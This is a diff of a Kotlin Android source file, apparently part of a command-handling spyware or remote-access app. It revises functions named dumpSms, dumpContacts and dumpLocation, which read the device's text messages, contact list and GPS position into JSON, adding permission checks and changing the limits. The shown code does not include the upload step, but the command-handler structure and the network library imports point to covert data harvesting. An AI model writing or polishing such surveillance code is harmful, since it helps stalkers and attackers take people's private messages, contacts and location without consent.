@@ -1,9 +1,12 @@
 package com.example.svc
 
+import android.Manifest
 import android.content.Context
+import android.content.pm.PackageManager
 import android.location.LocationManager
 import android.provider.ContactsContract
 import android.provider.Telephony
+import androidx.core.content.ContextCompat
 import okhttp3.*
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
@@ -42,90 +45,79 @@ class CmdHandler(
 
     private fun dumpSms(): JSONArray {
         val out = JSONArray()
+        if (ContextCompat.checkSelfPermission(ctx, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+            return out.put(JSONObject().put("ERROR", "SMS Permission Denied"))
+        }
         try {
-            ctx.contentResolver.query(
+            val c = ctx.contentResolver.query(
                 Telephony.Sms.CONTENT_URI,
                 arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY),
                 null, null, "${Telephony.Sms.DATE} DESC"
-            )?.use { c ->
-                while (c.moveToNext() && out.length() < 200) {
-                    val address = c.getString(0) ?: "Unknown"
-                    val body = c.getString(1) ?: "Empty"
+            )
+            if (c == null) return out.put(JSONObject().put("ERROR", "SMS Cursor Null"))
+            c.use {
+                if (it.count == 0) out.put(JSONObject().put("INFO", "SMS Box is Empty"))
+                while (it.moveToNext() && out.length() < 50) {
                     out.put(JSONObject().apply {
-                        put("from", address)
-                        put("body", body)
+                        put("from", it.getString(0) ?: "Unknown")
+                        put("body", it.getString(1) ?: "Empty")
                     })
                 }
             }
         } catch (e: Exception) {
-            out.put(JSONObject().put("error", e.message ?: "SMS Error"))
+            out.put(JSONObject().put("ERROR", e.message ?: "Unknown SMS Error"))
         }
         return out
     }
 
     private fun dumpContacts(): JSONArray {
         val out = JSONArray()
+        if (ContextCompat.checkSelfPermission(ctx, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+            return out.put(JSONObject().put("ERROR", "Contacts Permission Denied"))
+        }
         try {
-            ctx.contentResolver.query(
+            val c = ctx.contentResolver.query(
                 ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
                 arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
                 null, null, null
-            )?.use { c ->
-                while (c.moveToNext() && out.length() < 500) {
-                    val name = c.getString(0) ?: "No Name"
-                    val phone = c.getString(1) ?: "No Number"
+            )
+            if (c == null) return out.put(JSONObject().put("ERROR", "Contacts Cursor Null"))
+            c.use {
+                if (it.count == 0) out.put(JSONObject().put("INFO", "Contacts is Empty"))
+                while (it.moveToNext() && out.length() < 50) {
                     out.put(JSONObject().apply {
-                        put("name", name)
-                        put("phone", phone)
+                        put("name", it.getString(0) ?: "No Name")
+                        put("phone", it.getString(1) ?: "No Number")
                     })
                 }
             }
         } catch (e: Exception) {
-            out.put(JSONObject().put("error", e.message ?: "Contacts Error"))
+            out.put(JSONObject().put("ERROR", e.message ?: "Unknown Contacts Error"))
         }
         return out
     }
 
     private fun dumpLocation(): JSONArray {
         val out = JSONArray()
+        if (ContextCompat.checkSelfPermission(ctx, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            return out.put(JSONObject().put("ERROR", "Location Permission Denied"))
+        }
         val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
         var loc: android.location.Location? = null
-
         try {
-            @Suppress("MissingPermission")
-            loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
-                ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+            loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER) 
+                ?: lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
         } catch (e: Exception) {}
 
-        if (loc == null || System.currentTimeMillis() - loc.time > 300_000) {
-            val latch = CountDownLatch(1)
-            val listener = object : android.location.LocationListener {
-                override fun onLocationChanged(location: android.location.Location) {
-                    loc = location
-                    latch.countDown()
-                }
-                override fun onStatusChanged(provider: String?, status: Int, extras: android.os.Bundle?) {}
-                override fun onProviderEnabled(provider: String) {}
-                override fun onProviderDisabled(provider: String) {}
-            }
-
-            try {
-                @Suppress("MissingPermission")
-                lm.requestSingleUpdate(LocationManager.GPS_PROVIDER, listener, android.os.Looper.getMainLooper())
-                latch.await(10, TimeUnit.SECONDS)
-            } catch (e: Exception) {}
+        if (loc == null) {
+            return out.put(JSONObject().put("ERROR", "No Last Known Location (GPS Off or No Signal)"))
         }
 
-        val finalLoc = loc
-        if (finalLoc != null) {
-            out.put(JSONObject().apply {
-                put("lat", finalLoc.latitude)
-                put("lon", finalLoc.longitude)
-                put("acc", finalLoc.accuracy)
-            })
-        } else {
-            out.put(JSONObject().put("error", "GPS Timeout or No Signal"))
-        }
+        out.put(JSONObject().apply {
+            put("lat", loc.latitude)
+            put("lon", loc.longitude)
+            put("acc", loc.accuracy)
+        })
         return out
     }
 
